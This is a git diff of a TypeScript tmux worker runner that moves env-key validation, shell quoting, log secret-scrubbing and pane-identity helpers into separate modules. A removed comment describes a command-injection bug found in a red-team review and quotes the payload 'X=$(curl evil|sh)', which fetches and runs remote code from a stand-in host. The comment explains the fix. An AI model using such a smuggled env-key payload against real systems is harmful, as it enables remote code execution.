@@ -1,207 +1,18 @@
 import { spawn } from "node:child_process";
 import { createHash, randomUUID } from "node:crypto";
-import { symlink, open, readFile, stat, mkdir, rm, writeFile } from "node:fs/promises";
-import { watch } from "node:fs";
+import { symlink, readFile, stat, mkdir, rm, writeFile } from "node:fs/promises";
 import { basename, join, resolve } from "node:path";
-import { secretGuard, type WorkerProcess, type WorkerRunner, type WorkerInfo, type WorkerSpec } from "@ancientvoid/contracts";
-
+import { type WorkerProcess, type WorkerRunner, type WorkerInfo, type WorkerSpec } from "@ancientvoid/contracts";
+import { readPaneId, readPanePid, isPaneDead, isPaneMine, killSessionIfOurs } from "./tmux-panes.ts";
+import { SAFE_ENV_KEY, RESERVED_ENV_KEYS, SAFE_MARKER_VALUE, shellQuote, execTmux, stdinPath, pipeWriter, offsetPath, scrubFile, FileTailer } from "./tmux-io.ts";
 export const TMUX_PREFIX = "ancientvoid-";
+export { scrubFile };
 
-/**
- * BUG (found by an independent red-team review, 2026-09-18, T4.10): the
- * shell command line `spawn()` builds interpolates every `spec.env` KEY
- * unescaped and unvalidated — only VALUES were quoted. `spec.env` is
- * client-reachable (`SessionSpec.env` in `CreateSessionBody`, forwarded
- * unchanged by every adapter that spawns a worker), so an env key like
- * `` X=$(curl evil|sh) `` produced a real shell command-substitution RCE
- * when the resulting `env <keys...> <cmd>; echo ...` string reached
- * `tmux respawn-pane` (which runs it via the pane's shell) — reproduced
- * live: the exact string-building logic below, run through `sh -c`,
- * executed the injected command. POSIX only allows `[A-Za-z_][A-Za-z0-9_]*`
- * as a variable name; anything else is refused outright rather than
- * "sanitized" (a name containing `=` or `$(...)` has no safe rewritten
- * form that preserves intent — the caller's env object is simply wrong).
- */
-const SAFE_ENV_KEY = /^[A-Za-z_][A-Za-z0-9_]*$/;
 
-/** T17.5/ADR-0037: env keys the runner itself owns as pane markers. A caller
- * putting them into spec.env would fake another session's identity —
- * refused like an illegal key, same BUG-0012 reasoning (fail loud, no spawn). */
-const RESERVED_ENV_KEYS = new Set(["ANCIENTVOID_SESSION_ID", "ANCIENTVOID_WORKER_ID"]);
 
-/** T17.5: marker values are hub-internal ids (randomUUID / session ids).
- * Operationally "never user input" means: one token, nothing a tmux format
- * string, an env assignment or a shell could reinterpret. */
-const SAFE_MARKER_VALUE = /^[A-Za-z0-9][A-Za-z0-9_-]{0,127}$/;
 
-function shellQuote(value: string): string {
-  // Single-quote the whole value, escaping embedded single quotes the
-  // standard POSIX way ('\'') — properly escapes instead of the previous
-  // `replaceAll("'", "")`, which silently deleted embedded quotes instead
-  // of preserving them (found alongside the injection above; same file,
-  // same line, worth fixing together rather than leaving unsound
-  // value-quoting next to a freshly-fixed key-quoting bug).
-  return `'${value.replaceAll("'", `'\\''`)}'`;
-}
 
-function execTmux(args: string[], opts: { cwd?: string } = {}): Promise<{ code: number; stdout: string; stderr: string }> {
-  return new Promise((resolve, reject) => {
-    const proc = spawn("tmux", args, { cwd: opts.cwd, stdio: ["ignore", "pipe", "pipe"] });
-    let stdout = "";
-    let stderr = "";
-    proc.stdout.on("data", (d: Buffer) => (stdout += d.toString()));
-    proc.stderr.on("data", (d: Buffer) => (stderr += d.toString()));
-    proc.on("error", reject);
-    proc.on("close", (code) => resolve({ code: code ?? -1, stdout, stderr }));
-  });
-}
 
-/** T7.2: the FIFO a pipe-mode worker reads its stdin from. */
-function stdinPath(logPath: string): string {
-  return `${logPath}.in`;
-}
-
-/** Writes in order into the worker's stdin FIFO. The pane keeps a reader
- * open, so opening for write never blocks. The handle must be closed when
- * the worker ends — Node 26 treats a handle left to GC as an error. */
-function pipeWriter(fifo: string): { write: (data: string) => void; close: () => void } {
-  const handle = open(fifo, "w");
-  let chain: Promise<unknown> = handle;
-  let closed = false;
-  return {
-    write: (data) => {
-      if (closed) return;
-      chain = chain.then(() => handle).then((fh) => fh.write(data)).catch(() => undefined);
-    },
-    close: () => {
-      if (closed) return;
-      closed = true;
-      chain = chain.then(() => handle).then((fh) => fh.close()).catch(() => undefined);
-    },
-  };
-}
-
-function offsetPath(logPath: string): string {
-  return `${logPath}.offset`;
-}
-
-/**
- * BUG-0320: the pane log is on disk before anyone can look at it, so secrets
- * are overwritten in place — same length, so byte offsets stay valid and
- * `cat >>` keeps appending. Lines are the unit; invalid UTF-8 stays untouched.
- */
-export async function scrubFile(path: string, from = 0, to?: number): Promise<void> {
-  const fh = await open(path, "r+");
-  try {
-    const end = to ?? (await fh.stat()).size;
-    if (end <= from) return;
-    const buf = Buffer.alloc(end - from);
-    await fh.read(buf, 0, buf.length, from);
-    const decoder = new TextDecoder("utf-8", { fatal: true, ignoreBOM: true });
-    for (let start = 0; start < buf.length; ) {
-      const newline = buf.indexOf(10, start);
-      const stop = newline < 0 ? buf.length : newline;
-      let line: string | null = null;
-      try {
-        line = decoder.decode(buf.subarray(start, stop));
-      } catch {
-        // not text — leave it
-      }
-      if (line !== null) {
-        const masked = secretGuard.mask(line);
-        if (masked !== line) await fh.write(Buffer.from(masked, "utf8"), 0, stop - start, from + start);
-      }
-      start = stop + 1;
-    }
-  } finally {
-    await fh.close();
-  }
-}
-
-/** Tail a file line by line; used to stream pane output captured via pipe-pane. */
-class FileTailer {
-  private offset = 0;
-  private scrubbed = 0;
-  private watcher?: ReturnType<typeof watch>;
-  private closed = false;
-  private pumping = false;
-  private buffer = "";
-  private readonly listeners = new Set<(line: string) => void>();
-  private pollTimer?: NodeJS.Timeout;
-
-  private readonly path: string;
-  private readonly startOffset: number;
-
-  /** `startOffset` > 0 resumes an adopted worker (T5.6) where the previous
-   * hub stopped delivering lines. */
-  constructor(path: string, startOffset = 0) {
-    this.path = path;
-    this.startOffset = startOffset;
-  }
-
-  onLine(cb: (line: string) => void): void {
-    this.listeners.add(cb);
-  }
-
-  async start(): Promise<void> {
-    // Always read from byte 0. Seeking to EOF (the previous behaviour)
-    // dropped every line a short command had already written — the env
-    // pass-through test (`echo $GREETING`) finished before start() ran
-    // and then waited 600 ms on an empty buffer (found while P4.5 ran
-    // the existing suite; same class of race P12 T12.2 called "tmux
-    // unreliability").
-    this.offset = this.startOffset;
-    this.scrubbed = this.startOffset;
-    this.watcher = watch(this.path, { persistent: false }, () => void this.pump());
-    this.pollTimer = setInterval(() => void this.pump(), 250);
-    this.pollTimer.unref();
-    await this.pump();
-  }
-
-  private async pump(): Promise<void> {
-    if (this.closed || this.pumping) return;
-    this.pumping = true;
-    try {
-      const st = await stat(this.path);
-      if (st.size > this.offset) {
-        const fh = await open(this.path, "r");
-        try {
-          const len = st.size - this.offset;
-          const buf = Buffer.alloc(len);
-          await fh.read(buf, 0, len, this.offset);
-          this.offset += len;
-          this.buffer += buf.toString("utf8");
-          const lines = this.buffer.split("\n");
-          this.buffer = lines.pop() ?? "";
-          for (const line of lines) {
-            for (const cb of this.listeners) cb(line);
-          }
-          // T5.6: bytes of complete, delivered lines — where an adopting
-          // hub continues after a crash.
-          if (lines.length > 0) {
-            const delivered = this.offset - Buffer.byteLength(this.buffer, "utf8");
-            await writeFile(offsetPath(this.path), String(delivered));
-            // Listeners got the line as written (an adapter may send it back); the file does not keep it.
-            await scrubFile(this.path, this.scrubbed, delivered);
-            this.scrubbed = delivered;
-          }
-        } finally {
-          await fh.close();
-        }
-      }
-    } catch {
-      // file rotated/removed — stop quietly
-    } finally {
-      this.pumping = false;
-    }
-  }
-
-  stop(): void {
-    this.closed = true;
-    this.watcher?.close();
-    if (this.pollTimer) clearInterval(this.pollTimer);
-  }
-}
 
 /**
  * tmux-backed WorkerRunner (ADR-P0-3): workers survive daemon restarts and
@@ -418,13 +229,13 @@ ${wrapperBody}
     // BUG-0157: die unveränderliche Pane-ID dieser Generation ist das Ziel
     // aller Steuerung (kill/write/Status). Der Sessionname wird an den
     // Nachfolger vererbt — ein alter Handle darf ihn nie wieder ansteuern.
-    const paneId = await this.paneId(full);
+    const paneId = await readPaneId(full);
     const target = paneId !== undefined ? `%${paneId}` : full;
-    const pid = await this.panePid(target);
+    const pid = await readPanePid(target);
     // BUG-0157-Nachtrag (tmux 3.5a): Auf einem leeren Server recycled tmux
     // Pane-IDs — der Nachfolger bekam dieselbe %ID zurück. Identität einer
     // Pane ist erst ID + PID zusammen (PID lebt nur solange die Pane).
-    const paneIsMine = () => this.paneIsMine(target, paneId, pid);
+    const paneIsMine = () => isPaneMine(target, paneId, pid);
     const tailer = new FileTailer(logPath, startOffset);
     let exited = false;
     let exitCode: number | null = null;
@@ -445,7 +256,7 @@ ${wrapperBody}
 
     const checkExit = setInterval(async () => {
       if (exited) return;
-      const dead = await this.paneDead(target);
+      const dead = await isPaneDead(target);
       if (!dead) return;
       exited = true;
       clearInterval(checkExit);
@@ -473,7 +284,7 @@ ${wrapperBody}
       // BUG-0157: nur, wenn die Session noch UNSERE Pane enthält — einer
       // unter demselben Namen läuft eine Nachfolger-Generation: Der Name gehört
       // ihr jetzt, sie bleibt unbehelligt.
-      await this.killSessionIfOurs(full, paneId, pid);
+      await killSessionIfOurs(full, paneId, pid);
     }, 200);
 
     return {
@@ -491,7 +302,7 @@ ${wrapperBody}
       onExit: (cb) => exitCbs.add(cb),
       write: pipe ? pipe.write : (data) => void execTmux(["send-keys", "-t", target, "-l", data]),
       kill: async (signal) => {
-        if (signal === "SIGKILL") await this.killSessionIfOurs(full, paneId, pid);
+        if (signal === "SIGKILL") await killSessionIfOurs(full, paneId, pid);
         else if (await paneIsMine()) {
           await execTmux(["send-key", "-t", target, "C-c"]).catch(() => undefined);
           await new Promise((r) => setTimeout(r, 100));
@@ -499,59 +310,6 @@ ${wrapperBody}
       },
       exited: () => exitPromise,
     };
-  }
-
-  private async paneId(full: string): Promise<string | undefined> {
-    const res = await execTmux(["display-message", "-p", "-t", full, "#{pane_id}"]).catch(() => null);
-    const id = res && res.code === 0 ? res.stdout.trim().replace(/^%/, "") : "";
-    return id ? id : undefined;
-  }
-
-  private async panePid(target: string): Promise<number | undefined> {
-    const res = await execTmux(["display-message", "-p", "-t", target, "#{pane_pid}"]).catch(() => null);
-    const pid = res && res.code === 0 ? Number(res.stdout.trim()) : NaN;
-    return Number.isFinite(pid) && pid > 0 ? pid : undefined;
-  }
-
-  private async paneDead(target: string): Promise<boolean> {
-    // BUG-0157: exakte Pane-Adresse ("%<id>") statt Sessionname — der Name
-    // kann schon einem Nachfolger gehören, die Pane-ID nie. Ein nicht mehr
-    // existierendes Ziel (tmux-Fehler/leere Antwort) heißt: unsere Pane ist
-    // weg, also tot — auch wenn unter dem alten Namen längst ein Nachfolger
-    // läuft (BUG-0025s Präfix-Problem betrifft keine Pane-IDs).
-    const res = await execTmux(["display-message", "-p", "-t", target, "#{pane_dead}"]).catch(
-      () => null,
-    );
-    if (!res) return true; // tmux itself failed to run
-    if (res.code !== 0) return true;
-    const state = res.stdout.trim();
-    return state === "" || state === "1";
-  }
-
-  /** BUG-0157 (+ tmux 3.5a): Eine Pane gilt als unsere, wenn ID UND PID
-   * zusammenpassen — tmux recycled Pane-IDs, sobald der Server leer war.
-   * Eine tote Pane (remain-on-exit-Husk) liefert keine PID mehr, ist aber
-   * nachweislich tot: eine unter derselben ID recyclede Nachfolger-Pane
-   * wäre lebendig. Ohne Pane-ID (Legacy) bleibt der Namenspfad. */
-  private async paneIsMine(target: string, paneId: string | undefined, pid: number | undefined): Promise<boolean> {
-    if (paneId === undefined) return true;
-    const res = await execTmux(["display-message", "-p", "-t", target, "#{pane_pid}|#{pane_dead}"]).catch(() => null);
-    if (!res || res.code !== 0 || !res.stdout.trim()) return false; // Ziel existiert nicht (mehr)
-    const [panePid, dead] = res.stdout.trim().split("|");
-    if (dead === "1") return true; // unsere tote Husk — PID-Bestätigung unmöglich und unnötig
-    return pid === undefined || panePid === String(pid);
-  }
-
-  /** BUG-0157: kill-session nur, wenn die Session noch UNSERE Pane enthält —
-   * einer Nachfolger-Generation unter demselben Namen gehört der Name dann,
-   * sie bleibt unbehelligt. */
-  private async killSessionIfOurs(full: string, paneId: string | undefined, pid?: number): Promise<void> {
-    if (paneId === undefined) {
-      await execTmux(["kill-session", "-t", full]).catch(() => undefined);
-      return;
-    }
-    if (!(await this.paneIsMine(`%${paneId}`, paneId, pid))) return; // fremd oder weg — nichts anfassen
-    await execTmux(["kill-session", "-t", full]).catch(() => undefined);
   }
 
   async list(): Promise<WorkerInfo[]> {
